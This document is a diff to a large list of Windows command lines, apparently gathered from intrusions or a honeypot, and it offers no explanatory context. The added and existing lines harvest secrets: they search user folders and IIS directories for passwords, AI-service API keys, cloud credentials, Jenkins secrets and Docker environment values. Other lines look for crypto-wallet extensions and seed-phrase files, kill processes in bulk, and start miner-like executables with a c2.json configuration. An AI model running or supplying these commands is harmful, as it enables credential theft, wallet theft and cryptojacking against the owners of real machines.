@@ -27,8 +27,8 @@ cd /d "%TEMP%" & %SystemRoot%\System32\wbem\wmic.exe process where "name='cmd.ex
 (set) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (web.config) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.json) do @type "%f") > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
-(findstr /s /i "connectionString Password PWD machineKey appSettings" C:\inetpub\*.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 del /q C:/ProgramData/wuauclt.tmp 2>NUL & powershell -nop -c "echo 1" > C:/ProgramData/wuauclt.tmp 2>&1
+(findstr /s /i "connectionString Password PWD machineKey appSettings" C:\inetpub\*.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (findstr /s /i "Password ApiKey Secret connectionString" C:\inetpub\*.json) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (dir /s /b C:\inetpub) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
@@ -8084,6 +8084,7 @@ taskkill /F /PID 10724 >nul 2>&1
 taskkill /F /PID 10952 >nul 2>&1
 taskkill /F /PID 11136 >nul 2>&1
 taskkill /F /PID 11516 >nul 2>&1
+taskkill /F /PID 11524 >nul 2>&1
 taskkill /F /PID 12036 >nul 2>&1
 taskkill /F /PID 12716 >nul 2>&1
 taskkill /F /PID 4932 >nul 2>&1
@@ -8102,6 +8103,7 @@ taskkill /F /PID 8072 >nul 2>&1
 taskkill /F /PID 8176 >nul 2>&1
 taskkill /F /PID 9404 >nul 2>&1
 taskkill /F /PID 9588 >nul 2>&1
+taskkill /F /PID 9852 >nul 2>&1
 taskkill /F /PID 9976 >nul 2>&1
 taskkill /f /im w02b33.exe >nul 2>&1
 taskkill /f /im w02ea7.exe >nul 2>&1
@@ -8361,6 +8363,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w553a4.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5622a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w56f2a.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w57148.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w584db.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5a2d4.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w5c406.cmd"
@@ -8402,6 +8405,8 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w7f245.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w7f2e5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w7f31e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w7f66e.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w813a6.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w81520.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w828ae.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w82d5a.cmd"
@@ -8446,6 +8451,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\waf2bd.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb054a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb0980.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb106d.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb23fc.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7513.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wb7a47.cmd"
@@ -9123,6 +9129,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w553a4.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5622a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w56b40.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w56f2a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w57148.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w584db.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5976f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w5a2d4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9187,6 +9194,8 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w7eddc.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w7f245.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w7f2e5.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w7f31e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w7f66e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w813a6.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w828ae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w82d5a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w82f51.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9255,6 +9264,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\waf2bd.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\wafd13.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb054a.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb0980.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wb106d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb23fc.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb3831.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wb7513.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -11065,6 +11075,7 @@ echo T605635> C:/ProgramData/wuauclt.tmp
 echo T607436> C:/ProgramData/wuauclt.tmp
 echo T627261> C:/ProgramData/wuauclt.tmp
 echo T629967> C:/ProgramData/wuauclt.tmp
+echo T648892> C:/ProgramData/wuauclt.tmp
 echo TEST123
 echo TInDSInPD07yhcBBi0AIRYtADA9I8onC99KA5mAPhBYBAABEOcZ8ecdDDP////9EjWb/hfYPjm4BAAAx9kGDxAHrKWYPH0QAAEhjQyRmQYkMQEiJwkiDxgFEieCDwgEp8IlTJIXAD46VAAAAD7cMd2aFyQ+EiAAAAItDCPbEQHUIi1MkOVMofsxMiwP2xCB0uEyJwujQWQAAi1Mk67cPHwBBKfBEiUMM9sQED4XIAAAAQYP
 echo TMP=%TEMP%
@@ -12505,7 +12516,6 @@ taskkill /F /PID 11452 /PID 6564 >nul 2>&1
 taskkill /F /PID 11464 >nul 2>&1
 taskkill /F /PID 11480 >nul 2>&1
 taskkill /F /PID 11496 >nul 2>&1
-taskkill /F /PID 11524 >nul 2>&1
 taskkill /F /PID 11536 >nul 2>&1
 taskkill /F /PID 11552 >nul 2>&1
 taskkill /F /PID 11600 >nul 2>&1
@@ -12558,6 +12568,7 @@ taskkill /F /PID 12720 /PID 6904 >nul 2>&1
 taskkill /F /PID 12720 >nul 2>&1
 taskkill /F /PID 12744 >nul 2>&1
 taskkill /F /PID 12748 >nul 2>&1
+taskkill /F /PID 4804 >nul 2>&1
 taskkill /F /PID 4832 >nul 2>&1
 taskkill /F /PID 4880 >nul 2>&1
 taskkill /F /PID 4892 >nul 2>&1
@@ -12651,6 +12662,7 @@ taskkill /F /PID 7316 >nul 2>&1
 taskkill /F /PID 7320 >nul 2>&1
 taskkill /F /PID 7384 /PID 11600 >nul 2>&1
 taskkill /F /PID 7384 >nul 2>&1
+taskkill /F /PID 7484 >nul 2>&1
 taskkill /F /PID 7488 /PID 9700 >nul 2>&1
 taskkill /F /PID 7508 >nul 2>&1
 taskkill /F /PID 7536 >nul 2>&1
@@ -12739,7 +12751,6 @@ taskkill /F /PID 9708 >nul 2>&1
 taskkill /F /PID 9760 /PID 12352 >nul 2>&1
 taskkill /F /PID 9768 >nul 2>&1
 taskkill /F /PID 9804 >nul 2>&1
-taskkill /F /PID 9852 >nul 2>&1
 taskkill /F /PID 9856
 taskkill /F /PID 9860 >nul 2>&1
 taskkill /F /PID 9876 >nul 2>&1
@@ -13262,6 +13273,7 @@ whoami&echo NXPOOL:408b92d7&echo ===NX:wallets-core=== & for /d %u in (C:\Users\
 whoami&echo NXPOOL:40a86b48&for /f "delims=" %f in ('findstr /s /i /m /c:"ANTHROPIC_API_KEY" /c:"OPENAI_API_KEY" /c:"GEMINI_API_KEY" /c:"DEEPSEEK" /c:"sk-ant-" /c:"sk-or-v1-" /c:"sk-kimi-" /c:"xai-" /c:"AIza" /c:"hf_" /c:"gsk_" /c:"pplx-" /c:"vck_" *.env "C:\Users\*.env" "C:\inetpub\*.env" *.ini "C:\Users\*.ini" "C:\inetpub\*.ini" *.json "C:\Users\*.json" "C:\inetpub\*.json" *.yml "C:\Users\*.yml" "C:\inetpub\*.yml" *.yaml "C:\Users\*.yaml" "C:\inetpub\*.yaml" *.config "C:\Users\*.config" "C:\inetpub\*.config" *.php "C:\Users\*.php" "C:\inetpub\*.php" *.py "C:\Users\*.py" "C:\inetpub\*.py" *.js "C:\Users\*.js" "C:\inetpub\*.js" *.ts "C:\Users\*.ts" "C:\inetpub\*.ts" *.txt "C:\Users\*.txt" "C:\inetpub\*.txt" *.xml "C:\Users\*.xml" "C:\inetpub\*.xml" *.properties "C:\Users\*.properties" "C:\inetpub\*.properties" *.tfvars "C:\Users\*.tfvars" "C:\inetpub\*.tfvars" *.cfg "C:\Users\*.cfg" "C:\inetpub\*.cfg" 2^>nul') do @(echo ===NX:%f=== & type "%f" &
 whoami&echo NXPOOL:413b22d4&echo ===NX:process/environment=== & set
 whoami&echo NXPOOL:42af9fb5&echo ===NX:ai-env=== & set | findstr /i "OPENAI ANTHROPIC CLAUDE GEMINI GOOGLE_API AZURE_OPENAI AZURE_API SPEECH_KEY VISION_KEY LANGUAGE_KEY TRANSLATOR COGNITIVE MISTRAL COHERE CO_API HF_TOKEN HUGGINGFACE DEEPSEEK GROQ TOGETHER PERPLEXITY REPLICATE STABILITY ELEVEN XI_API ASSEMBLYAI FIREWORKS ANYSCALE OPENROUTER AI21 VOYAGE PINECONE WEAVIATE QDRANT LANGCHAIN LANGSMITH WANDB DATABRICKS CLOUDFLARE BASETEN MODAL RUNPOD LEPTON AWS_ACCESS AWS_SECRET"
+whoami&echo NXPOOL:4501bdfb&for /d %u in (C:\Users\*) do @for %f in ("%u\.git-credentials" "%u\.netrc" "%u\.npmrc" "%u\.pypirc" "%u\.s3cfg" "%u\.dockercfg" "%u\.docker\config.json" "%u\.kube\config" "%u\.aws\credentials" "%u\.aws\config" "%u\.config\gcloud\application_default_credentials.json" "%u\.config\gh\hosts.yml" "%u\.config\doctl\config.yaml") do @if exist %f (echo ===NX:%f=== & type %f & echo.)
 whoami&echo NXPOOL:4606b6c6&echo ===NX:ext-metamask=== & for /d %u in (C:\Users\*) do @dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn" 2>nul && echo [METAMASK-CHROME] %u & dir /b "%u\AppData\Local\Microsoft\Edge\User Data\Default\Local Extension Settings\ejbalbakoplchlghecdalmeeeajnimhm" 2>nul && echo [METAMASK-EDGE] %u
 whoami&echo NXPOOL:4609a0e6&echo ===NX:user-configs=== & dir /s /b C:\Users\*.env C:\Users\*.json C:\Users\*.config 2>nul
 whoami&echo NXPOOL:49340b9e&echo ===NX:ps-history=== & for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul | findstr /i "password key secret token apikey credential"
@@ -13270,6 +13282,7 @@ whoami&echo NXPOOL:4aa65f7a&for /d %u in (C:\Users\*) do @for %f in ("%u\.vault_
 whoami&echo NXPOOL:4e23fc0e&for /f "delims=" %f in ('findstr /s /i /m /c:"MAIL_HOST" /c:"SMTP_HOST" /c:"EMAIL_HOST" /c:"SENDGRID" /c:"MAILGUN" /c:"SENDINBLUE" /c:"BREVO" /c:"MANDRILL" /c:"SPARKPOST" /c:"POSTMARK" /c:"MAILJET" /c:"RESEND" /c:"SMTP2GO" /c:"ELASTICEMAIL" /c:"PEPIPOST" /c:"ZOHO" /c:"SG." /c:"xkeysib-" /c:"smtp.sendgrid.net" /c:"smtp.mailgun.org" *.env "C:\Users\*.env" "C:\inetpub\*.env" *.ini "C:\Users\*.ini" "C:\inetpub\*.ini" *.json "C:\Users\*.json" "C:\inetpub\*.json" *.yml "C:\Users\*.yml" "C:\inetpub\*.yml" *.yaml "C:\Users\*.yaml" "C:\inetpub\*.yaml" *.config "C:\Users\*.config" "C:\inetpub\*.config" *.php "C:\Users\*.php" "C:\inetpub\*.php" *.py "C:\Users\*.py" "C:\inetpub\*.py" *.js "C:\Users\*.js" "C:\inetpub\*.js" *.ts "C:\Users\*.ts" "C:\inetpub\*.ts" *.txt "C:\Users\*.txt" "C:\inetpub\*.txt" *.xml "C:\Users\*.xml" "C:\inetpub\*.xml" *.properties "C:\Users\*.properties" "C:\inetpub\*.properties" *.tfvars "C:\Users\*.tfvars" "C:\inetpub\*.tfvars" *.cfg "C:\Users\*.cfg" "C:\inetpub\*.cfg" 2^>nul') do @(echo ===NX:%f=== & type "%f" &
 whoami&echo NXPOOL:50ab88da&echo ===NX:ext-others=== & for /d %u in (C:\Users\*) do @dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\bfnaelmomeimhlpmgjnjophhpkkoljpa" 2>nul && echo [PHANTOM] %u & dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\hnfanknocfeofbddgcijnmhnfnkdnaad" 2>nul && echo [COINBASE] %u & dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\fhbohimaelbohpjbbldcngcnapndodjp" 2>nul && echo [BINANCE]
 whoami&echo NXPOOL:514e03d6&echo ===NX:ext-metamask=== & for /d %u in (C:\Users\*) do @dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn" 2>nul && echo [METAMASK-CHROME] %u & dir /b "%u\AppData\Local\Microsoft\Edge\User Data\Default\Local Extension Settings\ejbalbakoplchlghecdalmeeeajnimhm" 2>nul && echo [METAMASK-EDGE] %u
+whoami&echo NXPOOL:517baecd&echo ===NX:process/environment=== & set
 whoami&echo NXPOOL:51955db8&for /f %i in ('docker ps -q 2^>nul') do @(echo ===NX:docker/%i=== & docker inspect --format "{{range .Config.Env}}{{println .}}{{end}}" %i 2>nul | findstr /i "key token secret pass pwd credential auth private user host url dsn database db_ mysql postgres mongo redis amqp rabbit jdbc smtp mail aws azure gcp openai anthropic claude gemini kimi moonshot vercel api twilio stripe github gitlab slack discord supabase firebase cloudflare digitalocean shopify paypal telegram jwt session
 whoami&echo NXPOOL:526cd1c8&echo ===NX:cmdkey=== & cmdkey /list 2>nul
 whoami&echo NXPOOL:52ee7f30&echo ===NX:ai-configs=== & for /d %u in (C:\Users\*) do @dir /s /b "%u\.openai\*" "%u\.config\anthropic\*" "%u\.cache\huggingface\token" "%u\.replicate\*" "%u\.deepseek\*" "%u\.aws\credentials" "%u\.azure\accessTokens.json" "%u\.netrc" 2>nul
@@ -13287,6 +13300,7 @@ whoami&echo NXPOOL:64866b13&for /d %u in (C:\Users\*) do @for /r "%u\.azure" %f 
 whoami&echo NXPOOL:64b52d25&echo ===NX:machine.config=== & type "C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config" 2>nul & type "C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config" 2>nul
 whoami&echo NXPOOL:68676b15&for /d %u in (C:\Users\*) do @for /r "%u" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:692906d5&echo ===NX:ps-history=== & for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2>nul | findstr /i "password key secret token apikey credential"
+whoami&echo NXPOOL:69e56035&for /f %i in ('docker ps -q 2^>nul') do @(echo ===NX:docker/%i=== & docker inspect --format "{{range .Config.Env}}{{println .}}{{end}}" %i 2>nul | findstr /i "key token secret pass pwd credential auth private user host url dsn database db_ mysql postgres mongo redis amqp rabbit jdbc smtp mail aws azure gcp openai anthropic claude gemini kimi moonshot vercel api twilio stripe github gitlab slack discord supabase firebase cloudflare digitalocean shopify paypal telegram jwt session
 whoami&echo NXPOOL:6a2aa8b8&for /d %u in (C:\Users\*) do @for /r "%u\.azure" %f in (*.json *.config) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:6aa1b15d&echo ===NX:reg-vnc=== & reg query "HKLM\SOFTWARE\RealVNC\WinVNC4" /s 2>nul & reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s 2>nul & reg query "HKCU\Software\Martin Prikryl\WinSCP 2\Sessions" /s 2>nul
 whoami&echo NXPOOL:6b78acf1&for /d %u in (C:\Users\*) do @for %f in ("%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" "%u\.msmtprc" "%u\.mailrc" "%u\.git-credentials") do @if exist %f (echo ===NX:%f=== & type %f & echo.)
@@ -13302,6 +13316,7 @@ whoami&echo NXPOOL:78ebc6b4&for /d %u in (C:\Users\*) do @for %f in ("%u\.git-cr
 whoami&echo NXPOOL:78efaddc&echo ===NX:process/environment=== & set
 whoami&echo NXPOOL:79356e28&for /r "%CD%" %f in (.gitlab-ci.yml Jenkinsfile credentials.xml terraform.tfvars) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:79e267bc&for /d %u in (C:\Users\*) do @for %f in ("%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" "%u\.msmtprc" "%u\.mailrc" "%u\.git-credentials") do @if exist %f (echo ===NX:%f=== & type %f & echo.)
+whoami&echo NXPOOL:79f216ac&for /r "%CD%" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:7ab7ec09&for /r C:\inetpub %f in (web.config appsettings.json application.yml application.properties settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:7aeb3fc3&for /d %u in (C:\Users\*) do @(if exist "%u\.jenkins\credentials.xml" (echo ===NX:%u\.jenkins\credentials.xml=== & type "%u\.jenkins\credentials.xml" & echo.) & if exist "%u\.jenkins\secrets\master.key" (echo ===NX:%u\.jenkins\secrets\master.key=== & type "%u\.jenkins\secrets\master.key" & echo.) & if exist "%u\.jenkins\secrets\hudson.util.Secret" (echo ===NX:%u\.jenkins\secrets\hudson.util.Secret=[redacted] & certutil -encode -f "%u\.jenkins\secrets\hudson.util.Secret" - &
 whoami&echo NXPOOL:7be7aac5&echo ===NX:process/environment=== & set
@@ -13365,8 +13380,10 @@ whoami&echo NXPOOL:c4a10f4e&for /d %u in (C:\Users\*) do @for /r "%u\.azure" %f 
 whoami&echo NXPOOL:c56a2cb1&for /f "delims=" %f in ('findstr /s /i /m /c:"$ANSIBLE_VAULT" *.env "C:\Users\*.env" "C:\inetpub\*.env" *.ini "C:\Users\*.ini" "C:\inetpub\*.ini" *.json "C:\Users\*.json" "C:\inetpub\*.json" *.yml "C:\Users\*.yml" "C:\inetpub\*.yml" *.yaml "C:\Users\*.yaml" "C:\inetpub\*.yaml" *.config "C:\Users\*.config" "C:\inetpub\*.config" *.php "C:\Users\*.php" "C:\inetpub\*.php" *.py "C:\Users\*.py" "C:\inetpub\*.py" *.js "C:\Users\*.js" "C:\inetpub\*.js" *.ts "C:\Users\*.ts" "C:\inetpub\*.ts" *.txt "C:\Users\*.txt" "C:\inetpub\*.txt" *.xml "C:\Users\*.xml" "C:\inetpub\*.xml" *.properties "C:\Users\*.properties" "C:\inetpub\*.properties" *.tfvars "C:\Users\*.tfvars" "C:\inetpub\*.tfvars" *.cfg "C:\Users\*.cfg" "C:\inetpub\*.cfg" 2^>nul') do @(echo ===NX:%f=== & type "%f" &
 whoami&echo NXPOOL:c5fe84d5&echo ===NX:cmdkey=== & cmdkey /list 2>nul
 whoami&echo NXPOOL:c6c08795&echo ===NX:applicationHost=== & type "C:\Windows\System32\inetsrv\config\applicationHost.config" 2>nul
+whoami&echo NXPOOL:c96b2b96&for /r "%CD%" %f in (docker-compose.yml docker-compose.yaml appsettings.json application.yml application.properties config.json credentials.json) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:c96f481f&echo ===NX:seeds=== & for /d %u in (C:\Users\*) do @dir /s /b "%u\Desktop\seed*" "%u\Desktop\mnemonic*" "%u\Desktop\recovery*" "%u\Desktop\backup*" "%u\Desktop\wallet*" "%u\Documents\seed*" "%u\Documents\mnemonic*" "%u\Documents\recovery*" "%u\Documents\wallet*backup*" "%u\Downloads\seed*" "%u\Downloads\mnemonic*" 2>nul
 whoami&echo NXPOOL:c9c1e03f&echo ===NX:git-docker=== & for /d %u in (C:\Users\*) do @type "%u\.git-credentials" 2>nul & type "%u\.npmrc" 2>nul & type "%u\.docker\config.json" 2>nul
+whoami&echo NXPOOL:c9e5dcc6&for /r C:\inetpub %f in (web.config appsettings.json application.yml application.properties settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:c9e830cc&echo ===NX:ai-configs=== & for /d %u in (C:\Users\*) do @dir /s /b "%u\.openai\*" "%u\.config\anthropic\*" "%u\.cache\huggingface\token" "%u\.replicate\*" "%u\.deepseek\*" "%u\.aws\credentials" "%u\.azure\accessTokens.json" "%u\.netrc" 2>nul
 whoami&echo NXPOOL:cb15fa8f&echo ===NX:wallets-alt=== & for /d %u in (C:\Users\*) do @dir /s /b "%u\AppData\Roaming\atomic\Local Storage\leveldb\*" "%u\Documents\Monero\wallets\*" "%u\AppData\Local\Coinomi\Coinomi\wallets\*" "%u\AppData\Roaming\WalletWasabi\Client\Wallets\*.json" "%u\AppData\Roaming\com.liberty.jaxx\IndexedDB\*" "%u\AppData\Roaming\Guarda\Local Storage\leveldb\*" "%u\AppData\Roaming\Ledger Live\app.json" 2>nul
 whoami&echo NXPOOL:ce3a588d&echo ===NX:ai-tokens=== & for /d %u in (C:\Users\*) do @type "%u\.cache\huggingface\token" 2>nul & type "%u\.replicate\token" 2>nul & type "%u\.aws\credentials" 2>nul
@@ -13393,7 +13410,9 @@ whoami&echo NXPOOL:e2d52bb7&for /d %u in (C:\Users\*) do @for %f in ("%u\AppData
 whoami&echo NXPOOL:e5e7a610&echo ===NX:reg-vnc=== & reg query "HKLM\SOFTWARE\RealVNC\WinVNC4" /s 2>nul & reg query "HKCU\Software\SimonTatham\PuTTY\Sessions" /s 2>nul & reg query "HKCU\Software\Martin Prikryl\WinSCP 2\Sessions" /s 2>nul
 whoami&echo NXPOOL:e7fdf506&echo ===NX:ai-tokens=== & for /d %u in (C:\Users\*) do @type "%u\.cache\huggingface\token" 2>nul & type "%u\.replicate\token" 2>nul & type "%u\.aws\credentials" 2>nul
 whoami&echo NXPOOL:e90b2fd3&for /r "%CD%" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
+whoami&echo NXPOOL:e944dc40&for /d %u in (C:\Users\*) do @for /r "%u" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:e9645b18&for /d %u in (C:\Users\*) do @for /r "%u\.azure" %f in (*.json *.config) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
+whoami&echo NXPOOL:eb463598&for /r "%CD%" %f in (settings.inc.php LocalConfiguration.php AdditionalConfiguration.php LocalSettings.php configure.php config.inc.php local.php db.php general.php config.production.json ConnectionStrings.config parameters.yml database.js server.js plugins.js) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:ed3f0112&echo ===NX:ext-metamask=== & for /d %u in (C:\Users\*) do @dir /b "%u\AppData\Local\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn" 2>nul && echo [METAMASK-CHROME] %u & dir /b "%u\AppData\Local\Microsoft\Edge\User Data\Default\Local Extension Settings\ejbalbakoplchlghecdalmeeeajnimhm" 2>nul && echo [METAMASK-EDGE] %u
 whoami&echo NXPOOL:ed938ccb&for /r "%CD%" %f in (docker-compose.yml docker-compose.yaml appsettings.json application.yml application.properties config.json credentials.json) do @if exist "%f" (echo ===NX:%f=== & type "%f" & echo.)
 whoami&echo NXPOOL:ee52475f&echo ===NX:iis-history=== & for /r C:\inetpub\history %f in (applicationHost.config) do @type "%f" 2>nul | findstr /i "password userName"
@@ -13404,6 +13423,7 @@ whoami&echo NXPOOL:f2f558a4&echo ===NX:wallets-alt=== & for /d %u in (C:\Users\*
 whoami&echo NXPOOL:f32a793e&echo ===NX:ai-env=== & set | findstr /i "OPENAI ANTHROPIC CLAUDE GEMINI GOOGLE_API AZURE_OPENAI AZURE_API SPEECH_KEY VISION_KEY LANGUAGE_KEY TRANSLATOR COGNITIVE MISTRAL COHERE CO_API HF_TOKEN HUGGINGFACE DEEPSEEK GROQ TOGETHER PERPLEXITY REPLICATE STABILITY ELEVEN XI_API ASSEMBLYAI FIREWORKS ANYSCALE OPENROUTER AI21 VOYAGE PINECONE WEAVIATE QDRANT LANGCHAIN LANGSMITH WANDB DATABRICKS CLOUDFLARE BASETEN MODAL RUNPOD LEPTON AWS_ACCESS AWS_SECRET"
